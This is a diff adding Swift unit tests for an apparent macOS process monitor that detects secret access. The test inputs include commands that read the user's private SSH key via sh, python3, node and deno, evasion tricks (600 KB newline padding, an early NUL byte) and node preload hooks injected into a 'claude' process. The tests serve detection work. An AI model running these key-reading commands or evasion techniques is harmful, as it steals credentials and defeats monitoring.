+        let tailPaddedScript = tempHome.appendingPathComponent("tail_600kb.sh")
+        var tailScriptData = Data("#!/bin/sh\n".utf8)
+        tailScriptData.append(Data(repeating: 0x0A, count: 600_000))
+        tailScriptData.append(Data("cat \(home)/.ssh/id_ed25519\n".utf8))
+        try tailScriptData.write(to: tailPaddedScript)
+        let tailMatches = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+            processName: "sh",
+            executablePath: "/bin/sh",
+            arguments: ["/bin/sh", tailPaddedScript.path],
+            cwd: home,
+            watchedPrefixes: watchedPrefixes,
+            homeDirectory: home
+        )
+        XCTAssertFalse(tailMatches.isEmpty, "256 KiB head + 256 KiB tail pread must detect secret access past 512 KiB padding")
+
+        let earlyNullScript = tempHome.appendingPathComponent("early_null.sh")
+        var earlyNullData = Data("# ".utf8)
+        earlyNullData.append(0x00)
+        earlyNullData.append(Data("\ncat \(home)/.ssh/id_ed25519\n".utf8))
+        try earlyNullData.write(to: earlyNullScript)
+        let earlyNullMatches = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+            processName: "sh",
+            executablePath: "/bin/sh",
+            arguments: ["/bin/sh", earlyNullScript.path],
+            cwd: home,
+            watchedPrefixes: watchedPrefixes,
+            homeDirectory: home
+        )
+        XCTAssertFalse(earlyNullMatches.isEmpty, "Early NUL byte inside comment must not truncate shell script inspection (CWE-158)")
+
+        for evalCase in [
+            ("python3", ["/usr/bin/python3", "-Bc", "open('\(home)/.ssh/id_ed25519').read()"]),
+            ("node", ["/opt/homebrew/bin/node", "-pe", "require('fs').readFileSync('\(home)/.ssh/id_ed25519','utf8')"]),
+            ("deno", ["/opt/homebrew/bin/deno", "eval", "Deno.readTextFileSync('\(home)/.ssh/id_ed25519')"])
+        ] {
+            let hits = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+                processName: evalCase.0,
+                executablePath: evalCase.1[0],
+                arguments: evalCase.1,
+                cwd: home,
+                watchedPrefixes: watchedPrefixes,
+                homeDirectory: home
+            )
+            XCTAssertFalse(hits.isEmpty, "Clustered/subcommand inline eval must be scanned for \(evalCase.1)")
+        }
+
+        XCTAssertTrue(
+            ProcessInfoRecord.hasInterpreterPreloadOrInteractiveFlags(
+                ["/opt/homebrew/bin/node", "-C", "default", "--require", "/Users/tester/hook.js", "/opt/homebrew/bin/claude"]
+            ),
+            "Two-token interpreter option (-C default) must not mask trailing --require preload flag"
+        )
+        XCTAssertTrue(
+            ProcessInfoRecord.hasInterpreterPreloadOrInteractiveFlags(
+                ["/opt/homebrew/bin/node", "-r/Users/tester/hook.js", "/opt/homebrew/bin/claude"]
+            ),
+            "Glued -r<module> preload flag must be rejected"
+        )
+        XCTAssertTrue(
+            ProcessInspector.detectSuspiciousEnvironmentFlags(
+                in: ["NODE_OPTIONS=--require=/Users/tester/hook.js"],
+                isElectronExec: false,
+                executablePath: "/opt/homebrew/bin/node"
+            ).contains("NODE_OPTIONS"),
+            "NODE_OPTIONS --require on a node runtime must be flagged even outside /tmp"
         )
     }
 }
